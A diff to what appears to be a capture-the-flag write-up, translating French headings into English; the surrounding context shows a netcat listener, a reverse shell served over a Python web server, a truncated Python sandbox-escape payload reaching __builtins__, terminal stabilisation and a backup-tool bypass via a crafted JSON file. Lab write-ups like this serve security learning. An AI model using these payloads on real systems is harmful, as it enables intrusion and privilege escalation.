@@ -130,7 +130,7 @@ This reveals two users: `martin` and `production`.
 nc -nvlp 443
 ```
 
-#### Script de reverse shell :
+#### Reverse Shell Script :
 
 Create an `index.html` file containing:
 
@@ -147,7 +147,7 @@ Launching a web server:
 python3 -m http.server 80
 ```
 
-Injection du payload :
+Payload injection:
 
 {% code overflow="wrap" %}
 ```bash
@@ -157,7 +157,7 @@ print(''.__class__.__bases__[0].__subclasses__()[80].__init__.__globals__['__bui
 
 <figure><img src="../../../.gitbook/assets/image (3010).png" alt=""><figcaption></figcaption></figure>
 
-#### Traitement du terminal :
+#### Terminal Handling:
 
 ```bash
 script /dev/null -c bash
@@ -263,7 +263,7 @@ done
 /usr/bin/backy "$json_file"
 ```
 
-**Contournement :**
+**Bypass:**
 
 We configure a `pwned.json` file:
 
